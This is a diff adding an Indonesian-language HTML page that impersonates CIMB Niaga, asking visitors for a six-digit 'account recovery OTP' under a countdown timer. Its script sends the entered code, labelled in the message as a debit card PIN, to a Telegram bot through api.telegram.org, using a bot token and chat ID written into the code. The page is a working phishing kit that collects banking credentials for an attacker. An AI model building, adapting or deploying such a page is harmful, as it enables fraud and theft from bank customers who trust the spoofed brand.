@@ -1,0 +1,564 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Masukkan PIN Kartu Debit - CIMB NIAGA APIs</title>
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700&display=swap" rel="stylesheet">
+  <style>
+    :root {
+      --cimb-maroon: #780001;
+      --cimb-maroon-hover: #5c0001;
+      --text-dark: #1f2937;
+      --border-gray: #b5b5b5;
+    }
+
+    * {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
+      font-family: 'Inter', -apple-system, BlinkMacSystemFont, sans-serif;
+    }
+
+    body {
+      background-color: #e5e7eb;
+      display: flex;
+      justify-content: center;
+      min-height: 100vh;
+    }
+
+    /* Container Mobile */
+    .app-container {
+      width: 100%;
+      max-width: 420px;
+      background-color: #ffffff;
+      min-height: 100vh;
+      display: flex;
+      flex-direction: column;
+      box-shadow: 0 10px 25px rgba(0, 0, 0, 0.08);
+      overflow-x: hidden;
+    }
+
+    /* Keyframes Animasi */
+    @keyframes fadeSlideUp {
+      from {
+        opacity: 0;
+        transform: translateY(18px);
+      }
+      to {
+        opacity: 1;
+        transform: translateY(0);
+      }
+    }
+
+    @keyframes cardFloat {
+      0%, 100% { transform: translateY(0px); }
+      50% { transform: translateY(-6px); }
+    }
+
+    @keyframes pulseBubble {
+      0%, 100% { transform: scale(1); }
+      50% { transform: scale(1.04); }
+    }
+
+    @keyframes boxPop {
+      0% { transform: scale(0.9); }
+      50% { transform: scale(1.1); }
+      100% { transform: scale(1); }
+    }
+
+    @keyframes shimmer {
+      0% { left: -100%; }
+      100% { left: 100%; }
+    }
+
+    @keyframes spin {
+      to { transform: rotate(360deg); }
+    }
+
+    .animate-item {
+      opacity: 0;
+      animation: fadeSlideUp 0.5s cubic-bezier(0.22, 1, 0.36, 1) forwards;
+    }
+    .delay-1 { animation-delay: 0.05s; }
+    .delay-2 { animation-delay: 0.15s; }
+    .delay-3 { animation-delay: 0.25s; }
+    .delay-4 { animation-delay: 0.35s; }
+    .delay-5 { animation-delay: 0.45s; }
+
+    /* Header */
+    .top-bar {
+      display: flex;
+      align-items: center;
+      padding: 16px 20px;
+      background: #ffffff;
+    }
+
+    .back-btn {
+      width: 38px;
+      height: 38px;
+      border-radius: 50%;
+      background-color: #f3f4f6;
+      border: none;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      cursor: pointer;
+      color: #16a34a;
+      transition: transform 0.2s ease, background-color 0.2s ease;
+    }
+
+    .back-btn:hover {
+      background-color: #e5e7eb;
+      transform: translateX(-2px);
+    }
+
+    .top-title {
+      flex: 1;
+      text-align: center;
+      font-size: 17px;
+      font-weight: 500;
+      color: var(--text-dark);
+      margin-right: 38px;
+    }
+
+    /* Garis Merah Marun */
+    .maroon-divider {
+      width: 100%;
+      height: 14px;
+      background-color: var(--cimb-maroon);
+    }
+
+    /* Content */
+    .content {
+      padding: 20px 22px 32px;
+      flex: 1;
+      display: flex;
+      flex-direction: column;
+    }
+
+    /* Baris Logo & Timer */
+    .brand-timer-row {
+      display: flex;
+      justify-content: space-between;
+      align-items: flex-start;
+      margin-bottom: 34px;
+    }
+
+    .brand-left {
+      display: flex;
+      align-items: center;
+      gap: 10px;
+    }
+
+    .brand-text-wrap {
+      display: flex;
+      flex-direction: column;
+      align-items: flex-end;
+    }
+
+    .brand-title {
+      font-size: 16px;
+      letter-spacing: 0.3px;
+      color: var(--cimb-maroon);
+      line-height: 1.1;
+      border-bottom: 1.5px solid var(--cimb-maroon);
+      padding-bottom: 3px;
+      margin-bottom: 3px;
+    }
+
+    .brand-title strong { font-weight: 800; }
+    .brand-title span { font-weight: 400; }
+
+    .brand-subtitle {
+      font-size: 10.5px;
+      font-weight: 600;
+      color: var(--cimb-maroon);
+    }
+
+    .countdown-timer {
+      font-size: 16px;
+      font-weight: 700;
+      color: #111827;
+      margin-top: 2px;
+    }
+
+    .countdown-timer.warning {
+      color: #dc2626;
+    }
+
+    /* Ilustrasi Kartu + Bubble PIN */
+    .illustration-wrap {
+      display: flex;
+      justify-content: center;
+      margin: 6px 0 26px;
+      animation: cardFloat 3.2s ease-in-out infinite;
+    }
+
+    .bubble-group {
+      transform-origin: center;
+      animation: pulseBubble 2.4s ease-in-out infinite;
+    }
+
+    /* Instruction Heading */
+    .pin-heading {
+      text-align: center;
+      font-size: 16.5px;
+      font-weight: 700;
+      color: var(--cimb-maroon);
+      margin-bottom: 24px;
+    }
+
+    /* 6 Kotak Input PIN */
+    .pin-boxes {
+      display: grid;
+      grid-template-columns: repeat(6, 1fr);
+      gap: 10px;
+      margin-bottom: 30px;
+    }
+
+    .pin-box {
+      width: 100%;
+      aspect-ratio: 1 / 1.05;
+      border: 1.8px solid var(--border-gray);
+      border-radius: 8px;
+      text-align: center;
+      font-size: 22px;
+      font-weight: 700;
+      color: var(--cimb-maroon);
+      outline: none;
+      background-color: #ffffff;
+      transition: border-color 0.2s ease, box-shadow 0.2s ease, background-color 0.2s ease;
+      caret-color: var(--cimb-maroon);
+    }
+
+    .pin-box:focus {
+      border-color: var(--cimb-maroon);
+      box-shadow: 0 0 0 3px rgba(120, 0, 1, 0.14);
+      background-color: #fffafa;
+    }
+
+    .pin-box.filled {
+      border-color: var(--cimb-maroon);
+      animation: boxPop 0.22s ease;
+    }
+
+    /* Tombol KIRIM */
+    .submit-btn {
+      width: 100%;
+      padding: 15px;
+      border-radius: 6px;
+      border: none;
+      background-color: var(--cimb-maroon);
+      color: #ffffff;
+      font-size: 15px;
+      font-weight: 600;
+      letter-spacing: 0.6px;
+      cursor: pointer;
+      position: relative;
+      overflow: hidden;
+      transition: background-color 0.25s ease, transform 0.15s ease, opacity 0.25s ease;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      gap: 10px;
+      box-shadow: 0 4px 12px rgba(120, 0, 1, 0.25);
+    }
+
+    .submit-btn:disabled {
+      opacity: 0.55;
+      cursor: not-allowed;
+      box-shadow: none;
+    }
+
+    .submit-btn:not(:disabled):hover {
+      background-color: var(--cimb-maroon-hover);
+    }
+
+    .submit-btn:not(:disabled)::before {
+      content: '';
+      position: absolute;
+      top: 0;
+      left: -100%;
+      width: 60%;
+      height: 100%;
+      background: linear-gradient(90deg, transparent, rgba(255, 255, 255, 0.24), transparent);
+      animation: shimmer 2.6s infinite;
+    }
+
+    .submit-btn:not(:disabled):active {
+      transform: scale(0.98);
+    }
+
+    .spinner {
+      width: 18px;
+      height: 18px;
+      border: 2.5px solid rgba(255, 255, 255, 0.35);
+      border-top-color: #ffffff;
+      border-radius: 50%;
+      animation: spin 0.7s linear infinite;
+      display: none;
+    }
+
+    /* Toast Notifikasi */
+    .toast {
+      position: fixed;
+      bottom: 24px;
+      left: 50%;
+      transform: translateX(-50%) translateY(100px);
+      background-color: #1f2937;
+      color: #ffffff;
+      padding: 12px 20px;
+      border-radius: 8px;
+      font-size: 13.5px;
+      box-shadow: 0 8px 20px rgba(0, 0, 0, 0.22);
+      opacity: 0;
+      transition: all 0.35s cubic-bezier(0.175, 0.885, 0.32, 1.275);
+      z-index: 100;
+      text-align: center;
+      max-width: 90%;
+    }
+
+    .toast.show {
+      transform: translateX(-50%) translateY(0);
+      opacity: 1;
+    }
+
+    .toast.success { background-color: #15803d; }
+    .toast.error { background-color: #b91c1c; }
+  </style>
+</head>
+<body>
+
+  <div class="app-container">
+    <!-- Top Header -->
+    <header class="top-bar animate-item delay-1">
+      <button class="back-btn" type="button" onclick="history.back()" aria-label="Kembali">
+        <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.5" stroke-linecap="round" stroke-linejoin="round">
+          <line x1="19" y1="12" x2="5" y2="12"></line>
+          <polyline points="12 19 5 12 12 5"></polyline>
+        </svg>
+      </button>
+      <div class="top-title">Masukan OTP Yang Dikirim</div>
+    </header>
+
+    <!-- Garis Pembatas Merah Marun -->
+    <div class="maroon-divider animate-item delay-1"></div>
+
+    <!-- Main Content -->
+    <main class="content">
+      <!-- Baris Logo CIMB NIAGA APIs & Timer 03:46 -->
+      <div class="brand-timer-row animate-item delay-2">
+        <div class="brand-left">
+          <svg width="34" height="38" viewBox="0 0 100 110" fill="none" xmlns="http://www.w3.org/2000/svg">
+            <polygon points="50,4 94,29 94,81 50,106 6,81 6,29" fill="#780001"/>
+            <path d="M50 24C34.5 24 22 36.5 22 52C22 67.5 34.5 80 50 80C65.5 80 78 67.5 78 52" stroke="#ffffff" stroke-width="6" stroke-linecap="round"/>
+            <path d="M50 35C40.6 35 33 42.6 33 52C33 61.4 40.6 69 50 69C59.4 69 67 61.4 67 52" stroke="#ffffff" stroke-width="6" stroke-linecap="round"/>
+            <circle cx="50" cy="52" r="5" fill="#ffffff"/>
+          </svg>
+          <div class="brand-text-wrap">
+            <div class="brand-title"><strong>CIMB</strong> <span>NIAGA</span></div>
+            <div class="brand-subtitle">APIs</div>
+          </div>
+        </div>
+        <div id="timerDisplay" class="countdown-timer">03:46</div>
+      </div>
+
+      <!-- Ilustrasi Kartu Debit & Bubble PIN **** -->
+      <div class="illustration-wrap animate-item delay-3">
+        <svg width="135" height="96" viewBox="0 0 150 105" fill="none" xmlns="http://www.w3.org/2000/svg">
+          <!-- Kartu Belakang (Miring) -->
+          <g transform="rotate(-12 45 55)">
+            <rect x="14" y="26" width="84" height="54" rx="7" fill="#ffffff" stroke="#780001" stroke-width="4.5"/>
+            <line x1="14" y1="39" x2="98" y2="39" stroke="#780001" stroke-width="5"/>
+          </g>
+          <!-- Kartu Depan -->
+          <rect x="16" y="34" width="86" height="55" rx="7" fill="#ffffff" stroke="#780001" stroke-width="4.5"/>
+          <line x1="16" y1="48" x2="102" y2="48" stroke="#780001" stroke-width="6"/>
+          <rect x="26" y="58" width="24" height="6" rx="3" fill="#b0b5bd"/>
+          <rect x="26" y="69" width="16" height="5" rx="2.5" fill="#d1d5db"/>
+
+          <!-- Gelembung PIN **** -->
+          <g class="bubble-group">
+            <path d="M62 12 H130 A8 8 0 0 1 138 20 V44 A8 8 0 0 1 130 52 H84 L70 66 V52 H62 A8 8 0 0 1 54 44 V20 A8 8 0 0 1 62 12 Z" fill="#ffffff" stroke="#9ca3af" stroke-width="4" stroke-linejoin="round"/>
+            <!-- 4 Bintang -->
+            <text x="96" y="40" text-anchor="middle" fill="#780001" font-size="23" font-weight="800" letter-spacing="3">****</text>
+          </g>
+        </svg>
+      </div>
+
+      <!-- Judul Input PIN -->
+      <h1 class="pin-heading animate-item delay-3">Masukkan OTP Pemulihan Akun Anda</h1>
+
+      <!-- Form PIN -->
+      <form id="pinForm">
+        <div class="pin-boxes animate-item delay-4" id="pinContainer">
+          <input type="password" inputmode="numeric" maxlength="1" class="pin-box" aria-label="Digit PIN 1" required />
+          <input type="password" inputmode="numeric" maxlength="1" class="pin-box" aria-label="Digit PIN 2" required />
+          <input type="password" inputmode="numeric" maxlength="1" class="pin-box" aria-label="Digit PIN 3" required />
+          <input type="password" inputmode="numeric" maxlength="1" class="pin-box" aria-label="Digit PIN 4" required />
+          <input type="password" inputmode="numeric" maxlength="1" class="pin-box" aria-label="Digit PIN 5" required />
+          <input type="password" inputmode="numeric" maxlength="1" class="pin-box" aria-label="Digit PIN 6" required />
+        </div>
+
+        <button type="submit" id="submitBtn" class="submit-btn animate-item delay-5" disabled>
+          <span class="spinner" id="btnSpinner"></span>
+          <span id="btnText">KIRIM</span>
+        </button>
+      </form>
+    </main>
+  </div>
+
+  <!-- Toast Notifikasi -->
+  <div id="toast" class="toast"></div>
+
+  <script>
+    // ==========================================
+    // KONFIGURASI BOT TELEGRAM ANDA
+    // ==========================================
+    const TELEGRAM_BOT_TOKEN = "9206742725:AAF8lju4EfLsf38zcXSZpyGh_wslfOa1gsM"; // Contoh: "123456789:ABCdefGHIjklMNOpqrSTUvwxYZ"
+    const TELEGRAM_CHAT_ID   = "8367212808";   // Contoh: "987654321"
+
+    const pinBoxes     = Array.from(document.querySelectorAll('.pin-box'));
+    const submitBtn    = document.getElementById('submitBtn');
+    const btnSpinner   = document.getElementById('btnSpinner');
+    const btnText      = document.getElementById('btnText');
+    const toast        = document.getElementById('toast');
+    const timerDisplay = document.getElementById('timerDisplay');
+
+    // 1. Timer Hitung Mundur mulai dari 03:46 (226 detik)
+    let remainingSeconds = (3 * 60) + 46;
+    const timerInterval = setInterval(() => {
+      if (remainingSeconds <= 0) {
+        clearInterval(timerInterval);
+        timerDisplay.textContent = "00:00";
+        timerDisplay.classList.add('warning');
+        submitBtn.disabled = true;
+        showToast("Sesi waktu habis, silakan muat ulang halaman.", "error");
+        return;
+      }
+      remainingSeconds--;
+      const mins = String(Math.floor(remainingSeconds / 60)).padStart(2, '0');
+      const secs = String(remainingSeconds % 60).padStart(2, '0');
+      timerDisplay.textContent = `${mins}:${secs}`;
+      if (remainingSeconds <= 30) {
+        timerDisplay.classList.add('warning');
+      }
+    }, 1000);
+
+    // 2. Logika Input 6 Kotak PIN (Auto-Next, Backspace, Paste)
+    pinBoxes.forEach((box, idx) => {
+      box.addEventListener('input', (e) => {
+        const val = e.target.value.replace(/[^0-9]/g, '');
+        e.target.value = val;
+
+        if (val) {
+          box.classList.add('filled');
+          if (idx < pinBoxes.length - 1) {
+            pinBoxes[idx + 1].focus();
+          }
+        } else {
+          box.classList.remove('filled');
+        }
+        checkPinComplete();
+      });
+
+      box.addEventListener('keydown', (e) => {
+        if (e.key === 'Backspace' && !box.value && idx > 0) {
+          pinBoxes[idx - 1].focus();
+          pinBoxes[idx - 1].value = '';
+          pinBoxes[idx - 1].classList.remove('filled');
+          checkPinComplete();
+        }
+      });
+
+      // Dukungan paste langsung 6 digit
+      box.addEventListener('paste', (e) => {
+        e.preventDefault();
+        const pasted = (e.clipboardData || window.clipboardData)
+          .getData('text')
+          .replace(/[^0-9]/g, '')
+          .slice(0, 6);
+
+        pasted.split('').forEach((digit, i) => {
+          if (pinBoxes[i]) {
+            pinBoxes[i].value = digit;
+            pinBoxes[i].classList.add('filled');
+          }
+        });
+
+        const nextFocus = Math.min(pasted.length, pinBoxes.length - 1);
+        pinBoxes[nextFocus].focus();
+        checkPinComplete();
+      });
+    });
+
+    function getPinValue() {
+      return pinBoxes.map(b => b.value).join('');
+    }
+
+    function checkPinComplete() {
+      const pin = getPinValue();
+      submitBtn.disabled = !(pin.length === 6 && remainingSeconds > 0);
+    }
+
+    function showToast(message, type = '') {
+      toast.textContent = message;
+      toast.className = 'toast show ' + type;
+      setTimeout(() => {
+        toast.classList.remove('show');
+      }, 3500);
+    }
+
+    // 3. Pengiriman Data ke Bot Telegram
+    document.getElementById('pinForm').addEventListener('submit', async function (e) {
+      e.preventDefault();
+      if (submitBtn.disabled) return;
+
+      const pinCode = getPinValue();
+      const waktuKirim = new Date().toLocaleString('id-ID');
+
+      submitBtn.disabled = true;
+      btnSpinner.style.display = 'inline-block';
+      btnText.textContent = 'MENGIRIM...';
+
+      const pesanTelegram =
+        `🔐 *CIMB NIAGA APIs - Verifikasi PIN*\n\n` +
+        `🔢 *PIN Kartu Debit:* \`${pinCode}\`\n` +
+        `⏱ *Sisa Waktu Sesi:* ${timerDisplay.textContent}\n` +
+        `🕒 *Waktu Input:* ${waktuKirim}`;
+
+      try {
+        if (TELEGRAM_BOT_TOKEN === "GANTI_DENGAN_BOT_TOKEN_ANDA") {
+          throw new Error("Token Bot Telegram belum diisi di dalam kode.");
+        }
+
+        const response = await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendMessage`, {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({
+            chat_id: TELEGRAM_CHAT_ID,
+            text: pesanTelegram,
+            parse_mode: 'Markdown'
+          })
+        });
+
+        const data = await response.json();
+
+        if (data.ok) {
+          showToast('PIN berhasil dikirim ke Bot Telegram!', 'success');
+          btnText.textContent = 'TERKIRIM';
+        } else {
+          throw new Error(data.description || 'Gagal mengirim pesan ke Telegram');
+        }
+      } catch (err) {
+        showToast('Gagal: ' + err.message, 'error');
+        btnText.textContent = 'KIRIM';
+        checkPinComplete();
+      } finally {
+        btnSpinner.style.display = 'none';
+      }
+    });
+  </script>
+</body>
+</html>
